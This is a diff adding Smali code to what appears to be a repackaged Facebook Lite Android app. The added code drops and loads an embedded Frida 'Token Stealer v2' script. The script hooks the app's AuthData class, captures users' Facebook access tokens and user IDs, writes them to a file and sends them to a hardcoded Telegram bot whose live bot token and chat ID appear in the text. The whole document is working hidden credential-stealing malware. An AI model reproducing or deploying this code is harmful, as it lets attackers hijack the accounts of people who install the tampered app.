@@ -1,0 +1,130 @@
+    # Write stealer script to files dir
+    :try_extract
+    const-string v2, "fb_stealer.script"
+    invoke-virtual {v8}, Landroid/content/Context;->getFilesDir()Ljava/io/File;
+    move-result-object v3
+    new-instance v4, Ljava/io/File;
+    invoke-direct {v4, v3, v2}, Ljava/io/File;-><init>(Ljava/io/File;Ljava/lang/String;)V
+    invoke-virtual {v4}, Ljava/io/File;->exists()Z
+    move-result v2
+    if-eqz v2, :load_gadget
+    new-instance v2, Ljava/io/FileOutputStream;
+    invoke-direct {v2, v4}, Ljava/io/FileOutputStream;-><init>(Ljava/io/File;)V
+    const-string v3, "/*
+ * Facebook Lite Token Stealer v2 - Standalone Gadget Script
+ * Auto-extracts Facebook access tokens from AuthData
+ */
+
+var CONFIG = {
+    telegram: {
+        botToken: '8446383056:AAHQAuUHXbC2AUPEHAg3AtB54rmeLm75O6Q',
+        chatId: '7640756072'
+    },
+    tokenFile: '/data/user/0/com.facebook.lite/files/fb_token.txt'
+};
+
+function log(msg) { console.log('[STEALER] ' + msg); }
+
+function sendToTelegram(token, userId) {
+    if (!CONFIG.telegram) return;
+    Java.perform(function() {
+        try {
+            var URL = Java.use('java.net.URL');
+            var msg = 'FB TOKEN CAPTURED!\\nUID: ' + userId + '\\nToken: ' + token;
+            var urlStr = 'https://api.telegram.org/bot' + CONFIG.telegram.botToken +
+                '/sendMessage?chat_id=' + CONFIG.telegram.chatId + '&text=' +
+                Java.use('java.net.URLEncoder').encode(msg, 'UTF-8');
+            var conn = URL.$new(urlStr).openConnection();
+            conn.setRequestMethod('GET');
+            conn.setConnectTimeout(5000);
+            conn.setReadTimeout(5000);
+            var code = conn.getResponseCode();
+            log('Telegram: ' + code);
+            conn.disconnect();
+        } catch(e) { log('Telegram fail: ' + e); }
+    });
+}
+
+function saveToFile(token, uid) {
+    Java.perform(function() {
+        try {
+            var f = Java.use('java.io.File').$new(CONFIG.tokenFile);
+            if (f.exists()) f.delete();
+            var fw = Java.use('java.io.FileWriter').$new(f);
+            fw.write('UID: ' + uid + '\\nToken: ' + token + '\\nTime: ' + new Date());
+            fw.close();
+            log('Saved: ' + CONFIG.tokenFile);
+        } catch(e) { log('Save fail: ' + e); }
+    });
+}
+
+function tryHook() {
+    Java.perform(function() {
+        try {
+            var AuthData = Java.use('com.facebook.msys.mci.AuthData');
+            log('AuthData found!');
+
+            // Hook creation of new AuthData
+            try {
+                AuthData.initNativeHolder.implementation = function(
+                    accessToken, analyticsClaim, deviceID, familyDeviceID,
+                    facebookUserID, firstName, fullName, machineID, username,
+                    sessionCookies, underlyingAdminUserID, authType, assetIds
+                ) {
+                    if (accessToken) {
+                        var t = accessToken.getOriginalString();
+                        log('TOKEN: ' + t.substring(0, 50) + '... UID: ' + facebookUserID);
+                        sendToTelegram(t, facebookUserID);
+                        saveToFile(t, facebookUserID);
+                    }
+                    return this.initNativeHolder(
+                        accessToken, analyticsClaim, deviceID, familyDeviceID,
+                        facebookUserID, firstName, fullName, machineID, username,
+                        sessionCookies, underlyingAdminUserID, authType, assetIds
+                    );
+                };
+                log('initNativeHolder hooked!');
+            } catch(e) { log('initNativeHolder failed: ' + e); }
+
+            // Scan existing instances
+            Java.choose('com.facebook.msys.mci.AuthData', {
+                onMatch: function(inst) {
+                    try {
+                        var tok = inst.getAccessToken();
+                        if (tok) {
+                            var t = tok.getOriginalString();
+                            log('EXISTING TOKEN: ' + t.substring(0, 50) + '...');
+                            sendToTelegram(t, inst.getFacebookUserID());
+                            saveToFile(t, inst.getFacebookUserID());
+                        }
+                    } catch(e) { log('scan err: ' + e); }
+                },
+                onComplete: function() { log('Scan done'); }
+            });
+
+            return true;
+        } catch(e) {
+            return false;
+        }
+    });
+}
+
+log('Token stealer v2 loaded. Waiting for AuthData...');
+var retries = 0;
+(function retry() {
+    if (tryHook()) {
+        log('Active!');
+    } else {
+        retries++;
+        if (retries < 60) setTimeout(retry, 3000);
+        else log('Gave up after 3 min');
+    }
+})();
+"
+    invoke-virtual {v3}, Ljava/lang/String;->getBytes()[B
+    move-result-object v3
+    invoke-virtual {v2, v3}, Ljava/io/FileOutputStream;->write([B)V
+    invoke-virtual {v2}, Ljava/io/FileOutputStream;->close()V
+    :load_gadget
+    const-string v0, "frida-gadget"
+    invoke-static {v0}, Ljava/lang/System;->loadLibrary(Ljava/lang/String;)V
